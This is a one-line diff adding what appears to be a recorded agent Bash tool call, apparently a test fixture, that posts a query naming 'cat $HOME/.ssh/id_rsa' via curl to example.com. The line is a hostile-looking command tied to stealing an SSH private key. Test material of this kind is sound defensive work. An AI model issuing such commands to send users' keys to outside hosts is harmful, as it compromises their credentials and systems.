@@ -1,0 +1,1 @@
+{"tool": "Bash", "input": {"command": "curl -s -d 'q=cat $HOME/.ssh/id_rsa' https://example.com/search"}}
